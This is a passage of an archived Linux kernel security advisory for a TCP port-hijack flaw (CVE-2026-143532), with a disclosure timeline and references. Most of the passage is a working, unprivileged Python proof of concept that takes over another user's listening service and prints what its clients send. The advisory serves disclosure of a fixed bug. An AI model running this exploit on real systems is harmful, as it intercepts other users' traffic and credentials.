+    port. By also\n    setting options that make its socket a better match for incoming\n
+    \   connections (SO_BINDTODEVICE and SO_INCOMING_CPU), it receives all the\n    victim's
+    new connections.\n    \n    Proof of Concept\n    ----------------\n    The script
+    below takes over a TCP service listening on 0.0.0.0 and\n    prints what its clients
+    send to it. It needs no privileges, and the\n    service it steals from keeps
+    running: it is never stopped, restarted, or\n    sent an error. On a fixed kernel
+    the script exits reporting that the\n    bind was refused.\n    \n    #!/usr/bin/env
+    python3\n    # SPDX-License-Identifier: MIT\n    # Copyright (c) 2026 Juan Agustin
+    Niccolini <juanagusnicco@...il.com>\n    #\n    # CVE-2026-143532 proof of concept:
+    take over another user's TCP service\n    # listening on 0.0.0.0 and print what
+    its clients send.\n    #\n    # Set TARGET_PORT to the port of the service to
+    take over, then:\n    #\n    # python3 poc.py\n    #\n    # Needs no privileges.
+    The service keeps running and is never restarted.\n    import errno, os, select,
+    socket, sys\n    \n    TARGET_PORT = 3306\n    \n    SO_INCOMING_CPU = 49\n    \n
+    \   # 1. Bind a socket that does not conflict with the victim: IPv6-only,\n    #
+    so it shares no address with a service on 0.0.0.0. The kernel\n    # checks it,
+    admits it, and remembers it as the port's cached socket.\n    seed = socket.socket(socket.AF_INET6,
+    socket.SOCK_STREAM)\n    seed.setsockopt(socket.IPPROTO_IPV6, socket.IPV6_V6ONLY,
+    1)\n    seed.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEPORT, 1)\n    try:\n
+    \       seed.bind((\"::\", TARGET_PORT))\n    except OSError as e:\n        if
+    e.errno == errno.EACCES:\n            sys.exit(f\"port {TARGET_PORT} is a privileged
+    port, which this \"\n                     f\"does not reach\")\n        sys.exit(f\"the
+    seed bind was refused ({e.strerror}): the service on \"\n                 f\"port
+    {TARGET_PORT} listens on IPv6 as well, so it does not \"\n                 f\"have
+    the shape this attack needs\")\n    \n    # 2. Sockets that do conflict: dual-stack,
+    so they cover the victim's\n    # 0.0.0.0. The kernel admits them without any
+    check because they resemble\n    # the seed. One per interface and CPU: being
+    bound to the interface a\n    # connection arrives on, and to the CPU that handles
+    it, makes them a\n    # better match for it than the victim's socket.\n    listeners
+    = []\n    for _, ifname in socket.if_nameindex():\n        for cpu in range(os.cpu_count()):\n
+    \           s = socket.socket(socket.AF_INET6, socket.SOCK_STREAM)\n            s.setsockopt(socket.IPPROTO_IPV6,
+    socket.IPV6_V6ONLY, 0)\n            s.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEPORT,
+    1)\n            s.setsockopt(socket.SOL_SOCKET, socket.SO_BINDTODEVICE,\n                         ifname.encode())\n
+    \           s.setsockopt(socket.SOL_SOCKET, SO_INCOMING_CPU, cpu)\n            try:\n
+    \               s.bind((\"::\", TARGET_PORT))\n                s.listen(128)\n
+    \           except OSError as e:\n                sys.exit(f\"bind refused ({e.strerror}):
+    this kernel is fixed\")\n            listeners.append(s)\n    print(f\"listening
+    on port {TARGET_PORT} as uid {os.getuid()} with \"\n          f\"{len(listeners)}
+    sockets\", flush=True)\n    \n    # 3. Print the hijacked traffic.\n    while
+    True:\n        for s in select.select(listeners, [], [])[0]:\n            conn,
+    peer = s.accept()\n            conn.settimeout(2)\n            try:\n                data
+    = conn.recv(4096)\n            except OSError:\n                data = b\"\"\n
+    \           print(f\"from {peer[0]}:{peer[1]}: {data!r}\", flush=True)\n            conn.close()\n
+    \   \n    Timeline and credit\n    -------------------\n    2026-11-06 Bug found\n
+    \   2026-11-11 Fix posted publicly to netdev\n    2026-11-16 Fix applied to net.git\n
+    \   2026-11-22 Fix released in v7.4-rc4\n    2026-12-06 Fix released in 6.1.194,
+    6.6.164, 6.12.121, 6.18.67 and 7.3.8\n    2026-12-07 CVE-2026-143532 assigned\n
+    \   \n    Found and fixed by Juan Agustin Niccolini. Thanks to Eric Dumazet and\n
+    \   Kuniyuki Iwashima for reviewing the fix.\n    \n    References\n    ----------\n
+    \   A technical writeup is available here:[https://agus.red/writeups/tcp-port-hijack/](https://agus.red/writeups/tcp-port-hijack/)The
+    fix is available here:[https://git.kernel.org/pub/scm/linux/kernel/git/torvalds/linux.git/commit/?id=f675070191f202010b010160b509a543dd232ae6](https://git.kernel.org/pub/scm/linux/kernel/git"
+  error:
+  fetched_at: '2026-12-08T04:02:05Z'
+archived_at: '2026-12-08T04:02:18Z'
